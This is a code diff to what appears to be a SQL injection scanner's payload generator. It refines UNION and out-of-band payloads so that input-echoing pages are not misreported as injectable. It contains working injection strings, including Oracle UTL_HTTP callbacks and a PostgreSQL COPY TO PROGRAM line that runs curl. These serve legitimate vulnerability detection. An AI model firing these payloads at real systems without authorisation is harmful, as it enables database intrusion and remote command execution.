@@ -96,10 +96,11 @@ def union_payloads(marker_a: str, marker_b: str, max_columns: int = 5) -> tuple[
 
     The needle we look for is ``marker_a + marker_b`` — a string that never appears
     in the payload we send (the two halves are always separated by concat syntax).
-    So the needle can only surface if the database *executed* the UNION and joined
-    them, which cleanly distinguishes real injection from an app that merely reflects
-    (even reflects with the quotes HTML-escaped). Concat syntax is tried per vendor,
-    with the expression placed in every column so any rendered column reveals it."""
+    A database that executes the UNION joins them; so does a page that echoes the
+    input after stripping quotes, pipes or plus signs (a URL sanitiser on a "go back"
+    link does). The check tells the two apart with a control the database cannot run
+    (``checks.sqli._beyond_echo``). Concat syntax is tried per vendor, with the
+    expression placed in every column so any rendered column reveals it."""
     exprs = (
         f"CONCAT('{marker_a}','{marker_b}')",  # MySQL
         f"'{marker_a}'||'{marker_b}'",          # PostgreSQL / Oracle / SQLite
@@ -125,7 +126,10 @@ def oob_payloads(base: str, token: str, host: str) -> tuple[str, ...]:
     token is **never** placed next to the base as one contiguous URL: the HTTP
     payloads append it by SQL concatenation (Oracle ``||``) or shell expansion (the
     PostgreSQL ``curl``), so a plain URL fetcher that lifted a URL substring out of
-    the parameter would reach ``{base}`` with no token and go unattributed. Only a
+    the parameter would reach ``{base}`` with no token and go unattributed. Nor can
+    stripping punctuation join them: a word always stands between the base's ``/``
+    and the token (``TRIM``, ``echo``), and a filter that drops quotes, pipes,
+    spaces or backticks leaves letters where they are. Only a
     database that *executes* the expression assembles ``{base}/{token}`` and calls
     back — which is what keeps a generic server-side fetch (SSRF) from being read as
     blind SQL injection. The UNC payloads carry no token: the HTTP collaborator cannot
@@ -133,8 +137,12 @@ def oob_payloads(base: str, token: str, host: str) -> tuple[str, ...]:
     return (
         # Oracle — HTTP fetch; the ` || ` with surrounding spaces breaks any greedy
         # URL match before the token, so only SQL concatenation reaches {base}/{token}.
-        f"' || UTL_HTTP.REQUEST('{base}/' || '{token}') || '",
-        f"'; SELECT UTL_HTTP.REQUEST('{base}/' || '{token}') FROM dual-- -",
+        # The token sits inside TRIM(): a page that strips quotes, pipes and spaces
+        # from the value before fetching a URL out of it would otherwise join
+        # '{base}/' and '{token}' itself. Stripping punctuation cannot remove the
+        # letters of TRIM, so only a database that evaluates it gets the bare token.
+        f"' || UTL_HTTP.REQUEST('{base}/' || TRIM('{token}')) || '",
+        f"'; SELECT UTL_HTTP.REQUEST('{base}/' || TRIM('{token}')) FROM dual-- -",
         # PostgreSQL — shell out to curl; the token is produced by `echo` so it is not
         # part of any URL literal in the parameter, only assembled when the shell runs.
         f"'; COPY (SELECT '') TO PROGRAM 'curl {base}/`echo {token}`'-- -",
